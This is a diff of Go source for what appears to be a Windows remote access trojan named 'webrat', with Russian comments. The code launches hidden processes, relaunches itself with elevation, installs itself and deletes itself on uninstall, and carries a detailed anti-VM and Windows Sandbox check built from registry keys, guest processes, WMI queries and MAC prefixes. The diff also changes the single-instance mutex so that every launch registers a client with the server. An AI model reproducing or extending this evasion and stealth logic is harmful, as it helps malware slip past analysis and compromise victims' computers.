@@ -236,7 +236,6 @@ func hiddenCmd(name string, args ...string) *exec.Cmd {
 	return cc
 }
 
-// hiddenOut — запуск с таймаутом, вывод только stdout
 func hiddenOut(timeout time.Duration, name string, args ...string) (string, bool) {
 	ctx, cancel := context.WithTimeout(context.Background(), timeout)
 	defer cancel()
@@ -432,17 +431,12 @@ func typeText(s string) {
 // ======================================================================
 //  АНТИ ВИРТУАЛ
 //
-//  Две группы улик:
-//    strong (4 балла) — почти неоспоримые: SMBIOS и BIOS-строки, модель
-//    железа, серийник прошивки, модель диска, установленные гостевые
-//    службы и пакеты дополнений, процессы дополнений, Windows Sandbox;
-//    weak (1 балл) — косвенные: мало ядер, мало памяти, hypervisor-бит,
-//    MAC из гостевого OUI, generic-видеоадаптер.
-//
-//  Вердикт: strong >= 2  ИЛИ  (strong >= 1 И сумма >= 6).
-//  Одни weak порог не набирают, поэтому живой хост с Hyper-V, VBS или
-//  установленным VMware Workstation не отсеивается: у него strong = 0.
-//  Каждый прогон пишет %TEMP%\webrat\vm.log — видно, что именно сработало.
+//  strong (4) — SMBIOS, BIOS, модель железа, диск, гостевые службы и
+//  пакеты дополнений, процессы дополнений, windows sandbox.
+//  weak (1) — мало ядер, мало памяти, hypervisor-бит, MAC гостевого OUI.
+//  Вердикт: strong >= 2 ИЛИ (strong >= 1 И сумма >= 6). Одни weak порог
+//  не набирают — живой хост с Hyper-V, VBS или VMware Workstation не
+//  отсеивается. Причина всегда пишется в %TEMP%\webrat\vm.log.
 // ======================================================================
 
 const (
@@ -483,7 +477,6 @@ var vmProcs = []string{
 
 var vmSandboxProcs = []string{"windowsandbox.exe", "wsandboxclient.exe"}
 
-// ключи, которые есть только внутри гостя
 var vmGuestKeys = []string{
 	`HKLM\SOFTWARE\Oracle\VirtualBox Guest Additions`,
 	`HKLM\SOFTWARE\VMware, Inc.\VMware Tools`,
@@ -501,7 +494,6 @@ var vmGuestKeys = []string{
 	`HKLM\SYSTEM\CurrentControlSet\Services\xen`,
 }
 
-// драйверы, которые встречаются и на хосте с установленным гипервизором
 var vmWeakKeys = []string{
 	`HKLM\SYSTEM\CurrentControlSet\Services\vmci`,
 	`HKLM\SYSTEM\CurrentControlSet\Services\VMUSBArbService`,
@@ -525,7 +517,6 @@ var vmGpuWords = []string{
 	"qxl", "virtio", "hyper-v video",
 }
 
-// гостевые OUI (без разделителей)
 var vmMacPrefixes = []string{
 	"080027", "000C29", "005056", "000569", "001C14",
 	"525400", "00163E", "00155D", "0003FF", "001C42",
@@ -578,7 +569,6 @@ func vmMac(s string) string {
 func vmProbeRun() *vmProbe {
 	p := &vmProbe{}
 
-	// 1. реестр: прошивка, диск, scsi, system information
 	for _, k := range vmRegKeys {
 		out, ok := regQuery(k)
 		if !ok {
@@ -589,7 +579,6 @@ func vmProbeRun() *vmProbe {
 		}
 	}
 
-	// 2. гостевые пакеты и службы
 	for _, k := range vmGuestKeys {
 		if _, ok := regQuery(k); ok {
 			p.hit("key:"+k, true, "установлено: %s", k)
@@ -601,7 +590,6 @@ func vmProbeRun() *vmProbe {
 		}
 	}
 
-	// 3. процессы дополнений и песочницы
 	if out, ok := hiddenOut(6*time.Second, "tasklist", "/nh", "/fo", "csv"); ok {
 		l := strings.ToLower(out)
 		for _, proc := range vmProcs {
@@ -618,7 +606,6 @@ func vmProbeRun() *vmProbe {
 		}
 	}
 
-	// 4. WMI: прошивка, железо, диск, видео, cpu, mac
 	if out, ok := hiddenOut(25*time.Second, "powershell", "-NoProfile", "-NonInteractive", "-Command", vmScript); ok {
 		for _, line := range strings.Split(out, "\n") {
 			line = strings.TrimSpace(line)
@@ -679,7 +666,6 @@ func vmProbeRun() *vmProbe {
 		}
 	}
 
-	// 5. windows sandbox
 	if strings.HasPrefix(strings.ToLower(os.Getenv("USERNAME")), "wdagutilityaccount") {
 		p.hit("wdag-user", true, "служебная учётка WDAGUtilityAccount")
 	}
@@ -690,7 +676,6 @@ func vmProbeRun() *vmProbe {
 		p.hit("sandbox-host", true, "имя хоста %q", h)
 	}
 
-	// 6. совсем общее
 	if runtime.NumCPU() <= 2 {
 		p.hit("cpus", false, "логических ядер не больше двух (%d)", runtime.NumCPU())
 	}
@@ -747,16 +732,14 @@ func relaunchElevated() bool {
 	return true
 }
 
+// мьютекс оставляем как информацию, но второй экземпляр больше не выходит:
+// id детерминированный, сервер схлопывает дубли в одну запись,
+// поэтому клиент появляется всегда, сколько раз exe ни запусти
 func singleInstance() bool {
 	h, _ := os.Hostname()
 	name, _ := syscall.UTF16PtrFromString(`Local\webrat_` + h + "_" + os.Getenv("USERNAME"))
-	m, _, err := procCreateMutexW.Call(0, 0, uintptr(unsafe.Pointer(name)))
-	if m == 0 {
-		return true
-	}
-	mutexHandle = m
-	if e, ok := err.(syscall.Errno); ok && e == 183 {
-		return false
+	if m, _, _ := procCreateMutexW.Call(0, 0, uintptr(unsafe.Pointer(name))); m != 0 {
+		mutexHandle = m
 	}
 	return true
 }
@@ -1025,7 +1008,6 @@ func uninstall() {
 		`del /f /q "` + filepath.Join(dir, "wdt.vbs") + `" 2>nul`,
 		`del /f /q "` + filepath.Join(dir, "wdt.dat") + `" 2>nul`,
 		`del /f /q "` + filepath.Join(dir, "wr.vbs") + `" 2>nul`,
-		`del /f /q "` + filepath.Join(dir, "vm.log") + `" 2>nul`,
 		`rd /q "` + dir + `" 2>nul`,
 		`del /f /q "%~f0" 2>nul`,
 	}
@@ -1883,10 +1865,7 @@ func main() {
 		time.Sleep(400 * time.Millisecond)
 		return
 	}
-	if !singleInstance() {
-		time.Sleep(300 * time.Millisecond)
-		return
-	}
+	singleInstance()
 
 	procSetProcessDPIAware.Call()
 	install()
